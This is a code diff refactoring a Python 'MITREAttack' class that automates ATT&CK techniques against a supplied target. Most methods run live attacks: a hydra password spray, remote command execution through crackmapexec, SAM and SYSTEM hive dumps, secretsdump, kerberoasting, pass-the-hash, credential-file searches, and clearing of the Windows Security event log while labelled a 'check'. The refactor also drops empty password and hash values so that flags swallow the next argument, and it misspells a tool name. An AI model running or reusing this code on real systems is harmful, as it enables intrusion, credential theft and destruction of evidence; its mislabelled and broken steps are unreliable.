@@ -93,14 +93,13 @@ class MITREAttack:
 
     def T1591_001_gather_org(self, target):
         self.log(f"[*] T1591.001: Physical location gathering for {target}")
-        output = self.run_command(
-            f"curl -s 'https://ipinfo.io/{target}/json' 2>/dev/null || echo 'Could not resolve IP info'")
+        output = safe_exec.run_or(["curl", "-s", f"https://ipinfo.io/{target}/json"], fallback='Could not resolve IP info')
         self.results['T1591_001'] = output
         return output
 
     def T1591_002_gather_business_relations(self, target):
         self.log(f"[*] T1591.002: Business relationship mapping for {target}")
-        output = self.run_command(f"whois {target} 2>/dev/null | head -50", timeout=30)
+        output = safe_exec.run_lines(["whois", f"{target}"], head=50, timeout=30)
         self.results['T1591_002'] = output
         return output
 
@@ -153,22 +152,19 @@ class MITREAttack:
         self.log(f"[*] T1584.002: DNS zone transfer attempt on {target}")
         ns_result = self.run_command(f"dig +short NS {target} 2>/dev/null").strip()
         ns = ns_result.split('\n')[0] if ns_result else target
-        output = self.run_command(f"dig axfr {target} @{ns} 2>/dev/null || echo 'Zone transfer refused'")
+        output = safe_exec.run_or(["dig", "axfr", f"{target}", f"@{ns}"], fallback='Zone transfer refused')
         self.results['T1584_002'] = output
         return output
 
     def T1585_001_create_accounts(self, target):
         self.log(f"[*] T1585.001: Social media account recon for {target}")
-        output = self.run_command(f"sherlock {target} --timeout 15 2>/dev/null || echo 'sherlock not installed'")
+        output = safe_exec.run_or(["sherlock", f"{target}", "--timeout", "15"], fallback='sherlock not installed')
         self.results['T1585_001'] = output
         return output
 
     def T1586_001_compromise_accounts_social(self, target):
         self.log(f"[*] T1586.001: Password spray against {target} web services")
-        output = self.run_command(
-            f"hydra -l admin -P /usr/share/wordlists/rockyou.txt {target} http-get / -t 4 -f 2>/dev/null | head -20",
-            timeout=60
-        )
+        output = safe_exec.run_lines(["hydra", "-l", "admin", "-P", "/usr/share/wordlists/rockyou.txt", f"{target}", "http-get", "/", "-t", "4", "-f"], head=20, timeout=60)
         self.results['T1586_001'] = output
         return output
 
@@ -202,7 +198,7 @@ class MITREAttack:
 
     def T1588_004_obtain_exploits(self, target):
         self.log(f"[*] T1588.004: Searching for known exploits on {target}")
-        output = self.run_command(f"searchsploit {target} 2>/dev/null | head -30 || echo 'searchsploit not available'")
+        output = safe_exec.run_lines(["searchsploit", f"{target}"], head=30)
         self.results['T1588_004'] = output
         return output
 
@@ -247,7 +243,7 @@ class MITREAttack:
 
     def T1200_hardware_additions(self, target):
         self.log(f"[*] T1200: Scanning for new devices on network segment of {target}")
-        output = self.run_command(f"nmap -sn {target}/24 --open -oG - 2>/dev/null | grep 'Up'", timeout=60)
+        output = safe_exec.run_lines(["nmap", "-sn", f"{target}/24", "--open", "-oG", "-"], contains='Up', timeout=60)
         self.results['T1200'] = output
         return output
 
@@ -283,7 +279,7 @@ class MITREAttack:
 
     def T1195_001_supply_chain_hardware(self, target):
         self.log(f"[*] T1195.001: Checking {target} for vulnerable dependencies")
-        output = self.run_command(f"sslscan {target}:443 2>/dev/null || echo 'sslscan not available'")
+        output = safe_exec.run_or(["sslscan", f"{target}:443"], fallback='sslscan not available')
         self.results['T1195_001'] = output
         return output
 
@@ -307,18 +303,13 @@ class MITREAttack:
 
     def T1059_002_unix_shell(self, target):
         self.log(f"[*] T1059.002: SSH command execution on {target}")
-        output = self.run_command(
-            f"ssh -o ConnectTimeout=10 -o StrictHostKeyChecking=no root@{target} 'id; uname -a' 2>&1 | head -20",
-            timeout=15
-        )
+        output = safe_exec.run_lines(["ssh", "-o", "ConnectTimeout=10", "-o", "StrictHostKeyChecking=no", f"root@{target}", "id; uname -a"], head=20, timeout=15)
         self.results['T1059_002'] = output
         return output
 
     def T1059_003_windows_cmd(self, target):
         self.log(f"[*] T1059.003: Testing command execution via SMB on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} -x 'whoami' 2>/dev/null || echo 'SMB not accessible'", timeout=30
-        )
+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "-x", "whoami"], fallback='SMB not accessible', timeout=30)
         self.results['T1059_003'] = output
         return output
 
@@ -330,7 +321,7 @@ class MITREAttack:
 
     def T1059_005_visual_basic(self, target):
         self.log(f"[*] T1059.005: Checking for VBA macros via SMB on {target}")
-        output = self.run_command(f"smbclient -L {target} -N 2>/dev/null || echo 'SMB not accessible'", timeout=15)
+        output = safe_exec.run_or(["smbclient", "-L", f"{target}", "-N"], fallback='SMB not accessible', timeout=15)
         self.results['T1059_005'] = output
         return output
 
@@ -356,9 +347,7 @@ class MITREAttack:
 
     def T1053_003_cron(self, target):
         self.log(f"[*] T1053.003: Checking for cron-based persistence on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} -x 'cat /etc/crontab 2>/dev/null || schtasks /query' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30)
+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "-x", "cat /etc/crontab || schtasks /query"], fallback='SMB not accessible', timeout=30)
         self.results['T1053_003'] = output
         return output
 
@@ -378,16 +367,13 @@ class MITREAttack:
 
     def T1053_005_scheduled_task(self, target):
         self.log(f"[*] T1053.005: Scheduled task enumeration on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} -x 'schtasks /query /fo LIST' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30
-        )
+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "-x", "schtasks /query /fo LIST"], fallback='SMB not accessible', timeout=30)
         self.results['T1053_005'] = output
         return output
 
     def T1203_exploitation_for_client_exec(self, target):
         self.log(f"[*] T1203: Client-side exploitation test on {target}")
-        output = self.run_command(f"nikto -h {target} -Tuning 4 -timeout 5 2>/dev/null | head -30", timeout=60)
+        output = safe_exec.run_lines(["nikto", "-h", f"{target}", "-Tuning", "4", "-timeout", "5"], head=30, timeout=60)
         self.results['T1203'] = output
         return output
 
@@ -397,33 +383,25 @@ class MITREAttack:
 
     def T1098_account_manipulation(self, target):
         self.log(f"[*] T1098: Account manipulation check on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} --pass-pol 2>/dev/null || echo 'SMB not accessible'", timeout=30
-        )
+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "--pass-pol"], fallback='SMB not accessible', timeout=30)
         self.results['T1098'] = output
         return output
 
     def T1136_create_account(self, target):
         self.log(f"[*] T1136: Checking for create account capabilities on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} -M groupenum 2>/dev/null || echo 'SMB not accessible'", timeout=30
-        )
+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "-M", "groupenum"], fallback='SMB not accessible', timeout=30)
         self.results['T1136'] = output
         return output
 
     def T1543_001_systemd_service(self, target):
         self.log(f"[*] T1543.001: Systemd service persistence check on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} -x 'systemctl list-unit-files --type=service' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30)
+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "-x", "systemctl list-unit-files --type=service"], fallback='SMB not accessible', timeout=30)
         self.results['T1543_001'] = output
         return output
 
     def T1543_003_windows_service(self, target):
         self.log(f"[*] T1543.003: Windows service persistence check on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} -x 'sc query type= service state= all | findstr SERVICE_NAME' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30)
+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "-x", "sc query type= service state= all | findstr SERVICE_NAME"], fallback='SMB not accessible', timeout=30)
         self.results['T1543_003'] = output
         return output
 
@@ -437,18 +415,13 @@ class MITREAttack:
 
     def T1547_001_registry_run_keys(self, target):
         self.log(f"[*] T1547.001: Registry run key persistence check on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} -x 'reg query HKLM\\\\SOFTWARE\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30)
+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "-x", "reg query HKLM\\\\SOFTWARE\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run"], fallback='SMB not accessible', timeout=30)
         self.results['T1547_001'] = output
         return output
 
     def T1547_009_shortcut_modification(self, target):
         self.log(f"[*] T1547.009: Shortcut modification persistence on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} -x 'dir C:\\\\Users\\\\*\\\\AppData\\\\Roaming\\\\Microsoft\\\\Windows\\\\Start Menu\\\\Programs\\\\Startup' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30
-        )
+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "-x", "dir C:\\\\Users\\\\*\\\\AppData\\\\Roaming\\\\Microsoft\\\\Windows\\\\Start Menu\\\\Programs\\\\Startup"], fallback='SMB not accessible', timeout=30)
         self.results['T1547_009'] = output
         return output
 
@@ -482,27 +455,19 @@ class MITREAttack:
 
     def T1055_process_injection(self, target):
         self.log(f"[*] T1055: Process injection check on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} -x 'tasklist /v' 2>/dev/null | head -20 || echo 'SMB not accessible'",
-            timeout=30
-        )
+        output = safe_exec.run_lines(["crackmapexec", "smb", f"{target}", "-x", "tasklist /v"], head=20, timeout=30)
         self.results['T1055'] = output
         return output
 
     def T1134_access_token_manipulation(self, target):
         self.log(f"[*] T1134: Token manipulation check on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} -x 'whoami /priv' 2>/dev/null || echo 'SMB not accessible'", timeout=30
-        )
+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "-x", "whoami /priv"], fallback='SMB not accessible', timeout=30)
         self.results['T1134'] = output
         return output
 
     def T1548_002_bypass_uac(self, target):
         self.log(f"[*] T1548.002: UAC bypass check on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} -x 'reg query HKLM\\\\SOFTWARE\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Policies\\\\System /v EnableLUA' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30
-        )
+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "-x", "reg query HKLM\\\\SOFTWARE\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Policies\\\\System /v EnableLUA"], fallback='SMB not accessible', timeout=30)
         self.results['T1548_002'] = output
         return output
 
@@ -516,9 +481,7 @@ class MITREAttack:
 
     def T1484_domain_policy_modification(self, target):
         self.log(f"[*] T1484: Domain policy modification check on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} --pass-pol 2>/dev/null || echo 'SMB not accessible'", timeout=30
-        )
+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "--pass-pol"], fallback='SMB not accessible', timeout=30)
         self.results['T1484'] = output
         return output
 
@@ -544,18 +507,13 @@ class MITREAttack:
 
     def T1070_indicator_removal(self, target):
         self.log(f"[*] T1070: Indicator removal check on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} -x 'wevtutil cl Security 2>nul' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30
-        )
+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "-x", "wevtutil cl Security 2>nul"], fallback='SMB not accessible', timeout=30)
         self.results['T1070'] = output
         return output
 
     def T1112_modify_registry(self, target):
         self.log(f"[*] T1112: Registry modification check on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} -x 'reg query HKLM\\\\SYSTEM\\\\CurrentControlSet\\\\Control' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30)
+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "-x", "reg query HKLM\\\\SYSTEM\\\\CurrentControlSet\\\\Control"], fallback='SMB not accessible', timeout=30)
         self.results['T1112'] = output
         return output
 
@@ -569,18 +527,13 @@ class MITREAttack:
 
     def T1202_indirect_command_execution(self, target):
         self.log(f"[*] T1202: Indirect command execution check on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} -x 'where certutil 2>nul && where mshta 2>nul' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30)
+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "-x", "where certutil 2>nul && where mshta 2>nul"], fallback='SMB not accessible', timeout=30)
         self.results['T1202'] = output
         return output
 
     def T1218_011_rundll32(self, target):
         self.log(f"[*] T1218.011: Rundll32 abuse check on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} -x 'tasklist /m rundll32.dll 2>nul' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30
-        )
+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "-x", "tasklist /m rundll32.dll 2>nul"], fallback='SMB not accessible', timeout=30)
         self.results['T1218_011'] = output
         return output
 
@@ -602,10 +555,7 @@ class MITREAttack:
 
     def T1056_001_keylogging(self, target):
         self.log(f"[*] T1056.001: Keylogger detection on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} -x 'tasklist | findstr /i key' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30
-        )
+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "-x", "tasklist | findstr /i key"], fallback='SMB not accessible', timeout=30)
         self.results['T1056_001'] = output
         return output
 
@@ -615,26 +565,19 @@ class MITREAttack:
 
     def T1003_001_lsass_memory(self, target):
         self.log(f"[*] T1003.001: LSASS memory dump attempt on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} -x 'reg save HKLM\\\\SYSTEM C:\\\\temp\\\\system.hiv 2>nul' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30)
+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "-x", "reg save HKLM\\\\SYSTEM C:\\\\temp\\\\system.hiv 2>nul"], fallback='SMB not accessible', timeout=30)
         self.results['T1003_001'] = output
         return output
 
     def T1003_002_security_account_manager(self, target):
         self.log(f"[*] T1003.002: SAM database dump attempt on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} -x 'reg save HKLM\\\\SAM C:\\\\temp\\\\sam.hiv 2>nul' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30)
+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "-x", "reg save HKLM\\\\SAM C:\\\\temp\\\\sam.hiv 2>nul"], fallback='SMB not accessible', timeout=30)
         self.results['T1003_002'] = output
         return output
 
     def T1003_003_ntds(self, target):
         self.log(f"[*] T1003.003: NTDS.dit extraction attempt on {target}")
-        output = self.run_command(
-            f"secretsdump.py {target} 2>/dev/null || echo 'Impacket not available - manual extraction required'",
-            timeout=60
-        )
+        output = safe_exec.run_or(["secretsdump.py", f"{target}"], fallback='Impacket not available - manual extraction required', timeout=60)
         self.results['T1003_003'] = output
         return output
 
@@ -648,9 +591,7 @@ class MITREAttack:
 
     def T1558_003_kerberoasting(self, target):
         self.log(f"[*] T1558.003: Kerberoasting attempt on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} -M kerberoast 2>/dev/null || echo 'SMB/Kerberos not accessible'", timeout=60
-        )
+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "-M", "kerberoast"], fallback='SMB/Kerberos not accessible', timeout=60)
         self.results['T1558_003'] = output
         return output
 
@@ -664,25 +605,19 @@ class MITREAttack:
 
     def T1555_credentials_from_password_store(self, target):
         self.log(f"[*] T1555: Password store extraction on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} -x 'dir /s C:\\\\Users\\\\*\\\\*password* 2>nul' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30)
+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "-x", "dir /s C:\\\\Users\\\\*\\\\*password* 2>nul"], fallback='SMB not accessible', timeout=30)
         self.results['T1555'] = output
         return output
 
     def T1552_001_credentials_in_files(self, target):
         self.log(f"[*] T1552.001: Credentials in files check on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} -x 'findstr /si password *.txt *.ini *.config 2>nul' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30)
+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "-x", "findstr /si password *.txt *.ini *.config 2>nul"], fallback='SMB not accessible', timeout=30)
         self.results['T1552_001'] = output
         return output
 
     def T1552_006_group_policy_preferences(self, target):
         self.log(f"[*] T1552.006: Group Policy Preferences credential check on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} -M gpp_password 2>/dev/null || echo 'SMB not accessible'", timeout=30
-        )
+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "-M", "gpp_password"], fallback='SMB not accessible', timeout=30)
         self.results['T1552_006'] = output
         return output
 
@@ -698,7 +633,7 @@ class MITREAttack:
 
     def T1018_remote_system_discovery(self, target):
         self.log(f"[*] T1018: Remote system discovery on {target}")
-        output = self.run_command(f"nmap -sn {target}/24 -oG - 2>/dev/null | grep 'Up'", timeout=60)
+        output = safe_exec.run_lines(["nmap", "-sn", f"{target}/24", "-oG", "-"], contains='Up', timeout=60)
         self.results['T1018'] = output
         return output
 
@@ -720,64 +655,49 @@ class MITREAttack:
 
     def T1016_system_network_config(self, target):
         self.log(f"[*] T1016: System network configuration discovery on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} -x 'ipconfig /all' 2>/dev/null || echo 'SMB not accessible'", timeout=30
-        )
+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "-x", "ipconfig /all"], fallback='SMB not accessible', timeout=30)
         self.results['T1016'] = output
         return output
 
     def T1049_system_network_connections(self, target):
         self.log(f"[*] T1049: System network connections discovery on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} -x 'netstat -ano' 2>/dev/null || echo 'SMB not accessible'", timeout=30
-        )
+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "-x", "netstat -ano"], fallback='SMB not accessible', timeout=30)
         self.results['T1049'] = output
         return output
 
     def T1033_system_owner_user_discovery(self, target):
         self.log(f"[*] T1033: System owner/user discovery on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} -x 'whoami /all' 2>/dev/null || echo 'SMB not accessible'", timeout=30
-        )
+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "-x", "whoami /all"], fallback='SMB not accessible', timeout=30)
         self.results['T1033'] = output
         return output
 
     def T1069_permission_groups_discovery(self, target):
         self.log(f"[*] T1069: Permission groups discovery on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} -M groupenum 2>/dev/null || echo 'SMB not accessible'", timeout=30
-        )
+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "-M", "groupenum"], fallback='SMB not accessible', timeout=30)
         self.results['T1069'] = output
         return output
 
     def T1057_process_discovery(self, target):
         self.log(f"[*] T1057: Process discovery on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} -x 'tasklist /v' 2>/dev/null | head -20 || echo 'SMB not accessible'",
-            timeout=30
-        )
+        output = safe_exec.run_lines(["crackmapexec", "smb", f"{target}", "-x", "tasklist /v"], head=20, timeout=30)
         self.results['T1057'] = output
         return output
 
     def T1087_account_discovery(self, target):
         self.log(f"[*] T1087: Account discovery on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} -M smb-enum 2>/dev/null || echo 'SMB not accessible'", timeout=30
-        )
+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "-M", "smb-enum"], fallback='SMB not accessible', timeout=30)
         self.results['T1087'] = output
         return output
 
     def T1482_domain_trust_discovery(self, target):
         self.log(f"[*] T1482: Domain trust discovery on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} -M domain-trusts 2>/dev/null || echo 'SMB not accessible'", timeout=30
-        )
+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "-M", "domain-trusts"], fallback='SMB not accessible', timeout=30)
         self.results['T1482'] = output
         return output
 
     def T1614_system_location_discovery(self, target):
         self.log(f"[*] T1614: System location discovery on {target}")
-        output = self.run_command(f"curl -s 'https://ipinfo.io/{target}/json' 2>/dev/null || echo 'Could not resolve'")
+        output = safe_exec.run_or(["curl", "-s", f"https://ipinfo.io/{target}/json"], fallback='Could not resolve')
         self.results['T1614'] = output
         return output
 
@@ -795,9 +715,7 @@ class MITREAttack:
 
     def T1021_remote_services(self, target):
         self.log(f"[*] T1021: Remote services lateral movement on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} -u admin -p '' --shares 2>/dev/null || echo 'SMB not accessible'", timeout=30
-        )
+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "-u", "admin", "-p", "--shares"], fallback='SMB not accessible', timeout=30)
         self.results['T1021'] = output
         return output
 
@@ -809,18 +727,13 @@ class MITREAttack:
 
     def T1021_002_smb_admin(self, target):
         self.log(f"[*] T1021.002: SMB lateral movement on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} --shares -u admin -p '' 2>/dev/null || echo 'SMB not accessible'", timeout=30
-        )
+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "--shares", "-u", "admin", "-p"], fallback='SMB not accessible', timeout=30)
         self.results['T1021_002'] = output
         return output
 
     def T1021_003_dcom(self, target):
         self.log(f"[*] T1021.003: DCOM lateral movement on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} -M dcom_exec -o ACTION=TEST 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30
-        )
+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "-M", "dcom_exec", "-o", "ACTION=TEST"], fallback='SMB not accessible', timeout=30)
         self.results['T1021_003'] = output
         return output
 
@@ -832,26 +745,19 @@ class MITREAttack:
 
     def T1570_lateral_tool_transfer(self, target):
         self.log(f"[*] T1570: Lateral tool transfer check on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} --shares 2>/dev/null | grep -i 'READ\\|WRITE' || echo 'SMB not accessible'",
-            timeout=30
-        )
+        output = safe_exec.run_lines(["crackmapexec", "smb", f"{target}", "--shares"], contains='READ\\\\|WRITE', timeout=30)
         self.results['T1570'] = output
         return output
 
     def T1550_002_silver_ticket(self, target):
         self.log(f"[*] T1550.002: Pass the Hash on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} --pass-the-hash -u Administrator -H '' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30)
+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "--pass-the-hash", "-u", "Administrator", "-H"], fallback='SMB not accessible', timeout=30)
         self.results['T1550_002'] = output
         return output
 
     def T1550_003_pass_the_ticket(self, target):
         self.log(f"[*] T1550.003: Pass the Ticket check on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} -M kerberoast 2>/dev/null || echo 'SMB/Kerberos not accessible'", timeout=30
-        )
+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "-M", "kerberoast"], fallback='SMB/Kerberos not accessible', timeout=30)
         self.results['T1550_003'] = output
         return output
 
@@ -869,52 +775,37 @@ class MITREAttack:
 
     def T1005_data_from_local_system(self, target):
         self.log(f"[*] T1005: Data collection from local system on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} --shares 2>/dev/null || echo 'SMB not accessible'", timeout=30
-        )
+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "--shares"], fallback='SMB not accessible', timeout=30)
         self.results['T1005'] = output
         return output
 
     def T1039_data_from_network_shared_drive(self, target):
         self.log(f"[*] T1039: Data from network shared drive on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} -M spider_plus 2>/dev/null || echo 'SMB not accessible'", timeout=60
-        )
+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "-M", "spider_plus"], fallback='SMB not accessible', timeout=60)
         self.results['T1039'] = output
         return output
 
     def T1074_001_data_staged_local(self, target):
         self.log(f"[*] T1074.001: Local data staging on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} -x 'dir C:\\\\temp\\\\*.zip 2>nul' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30
-        )
+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "-x", "dir C:\\\\temp\\\\*.zip 2>nul"], fallback='SMB not accessible', timeout=30)
         self.results['T1074_001'] = output
         return output
 
     def T1074_002_data_staged_remote(self, target):
         self.log(f"[*] T1074.002: Remote data staging on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} --shares 2>/dev/null | grep -i 'READ\\|WRITE' || echo 'SMB not accessible'",
-            timeout=30
-        )
+        output = safe_exec.run_lines(["crackmapexec", "smb", f"{target}", "--shares"], contains='READ\\\\|WRITE', timeout=30)
         self.results['T1074_002'] = output
         return output
 
     def T1119_automatic_collection(self, target):
         self.log(f"[*] T1119: Automatic collection check on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} -x 'dir /s /b C:\\\\Users\\\\*\\\\Documents\\\\* 2>nul | head -20' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30)
+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "-x", "dir /s /b C:\\\\Users\\\\*\\\\Documents\\\\* 2>nul | head -20"], fallback='SMB not accessible', timeout=30)
         self.results['T1119'] = output
         return output
 
     def T1113_screen_capture(self, target):
         self.log(f"[*] T1113: Screen capture capability check on {target}")
-        output = self.run_command(
-            f"crackapexec smb {target} -x 'where snippingtool 2>nul' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30
-        )
+        output = safe_exec.run_or(["crackapexec", "smb", f"{target}", "-x", "where snippingtool 2>nul"], fallback='SMB not accessible', timeout=30)
         self.results['T1113'] = output
         return output
 
@@ -928,34 +819,25 @@ class MITREAttack:
 
     def T1056_002_input_capture(self, target):
         self.log(f"[*] T1056.002: Input capture (GUI input) check on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} -x 'tasklist /m 2>nul | findstr /i mouse' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30)
+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "-x", "tasklist /m 2>nul | findstr /i mouse"], fallback='SMB not accessible', timeout=30)
         self.results['T1056_002'] = output
         return output
 
     def T1125_video_capture(self, target):
         self.log(f"[*] T1125: Video capture capability check on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} -x 'where ffmpeg 2>nul || where powershell 2>nul' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30)
+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "-x", "where ffmpeg 2>nul || where powershell 2>nul"], fallback='SMB not accessible', timeout=30)
         self.results['T1125'] = output
         return output
 
     def T1115_clipboard_data(self, target):
         self.log(f"[*] T1115: Clipboard data collection on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} -x 'powershell Get-Clipboard 2>nul' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30
-        )
+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "-x", "powershell Get-Clipboard 2>nul"], fallback='SMB not accessible', timeout=30)
         self.results['T1115'] = output
         return output
 
     def T1560_001_archive_collected_data(self, target):
         self.log(f"[*] T1560.001: Archive collected data check on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} -x 'where rar 2>nul || where 7z 2>nul || where zip 2>nul' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30)
+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "-x", "where rar 2>nul || where 7z 2>nul || where zip 2>nul"], fallback='SMB not accessible', timeout=30)
         self.results['T1560_001'] = output
         return output
 
@@ -1150,18 +1032,13 @@ class MITREAttack:
 
     def T1567_002_exfil_to_cloud_storage(self, target):
         self.log(f"[*] T1567.002: Exfil to cloud storage check on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} -x 'powershell (Get-NetTCPConnection -State Established).RemoteAddress 2>nul | findstr google amazon dropbox' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30
-        )
+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "-x", "powershell (Get-NetTCPConnection -State Established).RemoteAddress 2>nul | findstr google amazon dropbox"], fallback='SMB not accessible', timeout=30)
         self.results['T1567_002'] = output
         return output
 
     def T1029_scheduled_transfer(self, target):
         self.log(f"[*] T1029: Scheduled data transfer check on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} -x 'schtasks /query /fo LIST 2>nul | findstr /i transfer' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30)
+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "-x", "schtasks /query /fo LIST 2>nul | findstr /i transfer"], fallback='SMB not accessible', timeout=30)
         self.results['T1029'] = output
         return output
 
@@ -1187,33 +1064,25 @@ class MITREAttack:
 
     def T1485_data_destruction(self, target):
         self.log(f"[*] T1485: Data destruction capability check on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} --shares 2>/dev/null | grep -i 'READ\\|WRITE' || echo 'SMB not accessible'",
-            timeout=30
-        )
+        output = safe_exec.run_lines(["crackmapexec", "smb", f"{target}", "--shares"], contains='READ\\\\|WRITE', timeout=30)
         self.results['T1485'] = output
         return output
 
     def T1490_inhibit_system_recovery(self, target):
         self.log(f"[*] T1490: System recovery inhibition check on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} -x 'vssadmin list shadows 2>nul' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30
-        )
+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "-x", "vssadmin list shadows 2>nul"], fallback='SMB not accessible', timeout=30)
         self.results['T1490'] = output
         return output
 
     def T1491_001_internal_defacement(self, target):
         self.log(f"[*] T1491.001: Internal defacement check on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} -x 'dir C:\\\\inetpub\\\\wwwroot 2>nul' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30)
